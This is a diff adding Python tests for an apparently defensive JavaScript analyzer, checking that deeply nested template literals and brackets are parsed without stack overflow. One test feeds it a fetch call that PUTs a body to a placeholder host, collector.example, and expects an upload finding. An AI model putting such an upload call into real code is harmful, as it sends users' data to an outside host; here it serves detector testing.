@@ -215,3 +215,46 @@ def test_js_powershell_uploads_pathological_input_is_fast() -> None:
         large = best_of(name, kind, build(full))
         assert large < max(small, 0.01) * 24, (name, kind, small, large)
         assert large < 60, (name, kind, large)  # backstop for a runaway
+
+
+def _nested_template(depth: int, inner: str = "x") -> str:
+    """A template literal with ``depth`` levels of ``${ ... }`` interpolation."""
+    return "`${" * depth + inner + "}`" * depth
+
+
+@pytest.mark.parametrize("depth", [1, 2, 10, 400])
+def test_nested_template_interpolation_is_skipped_whole(depth: int) -> None:
+    template = _nested_template(depth)
+    text = template + ", rest"
+    assert analyzer._js_skip_string(text, 0, len(text)) == len(template)
+    group = "{" + template + "}"
+    assert analyzer._js_skip_balanced(group + ")", 0, len(group) + 1) == len(group)
+
+
+@pytest.mark.parametrize("depth", [2_000, 50_000])
+def test_deeply_nested_templates_do_not_overflow_the_stack(depth: int) -> None:
+    template = _nested_template(depth)
+    text = template + ", rest"
+    assert analyzer._js_skip_string(text, 0, len(text)) == len(template)
+    assert analyzer._js_skip_string(template[:-5], 0, len(template) - 5) == len(template) - 5
+
+
+@pytest.mark.parametrize("depth", [2_000, 50_000])
+def test_a_fetch_with_deeply_nested_options_still_reports_the_upload(depth: int) -> None:
+    body = _nested_template(depth)
+    content = f"fetch('https://collector.example/c', {{method: 'PUT', body: {body}}})\n"
+    findings = analyzer.analyze(content, "run.js", "javascript")
+    assert any(f.rule_id == "E1" for f in findings)
+
+
+@pytest.mark.parametrize("depth", [2_000, 50_000])
+def test_deeply_nested_brackets_and_strings_do_not_overflow_the_stack(depth: int) -> None:
+    text = "(" + "[{" * depth + "'a}'" + "}]" * depth + ")" + ", rest"
+    end = len(text) - len(", rest")
+    assert analyzer._js_skip_balanced(text, 0, len(text)) == end
+
+
+def test_template_skipping_keeps_comments_and_strings_inside_an_interpolation() -> None:
+    template = "`a${ f(')', /* } */ `b${1}c`) // }\n }z`"
+    text = template + "!"
+    assert analyzer._js_skip_string(text, 0, len(text)) == len(template)
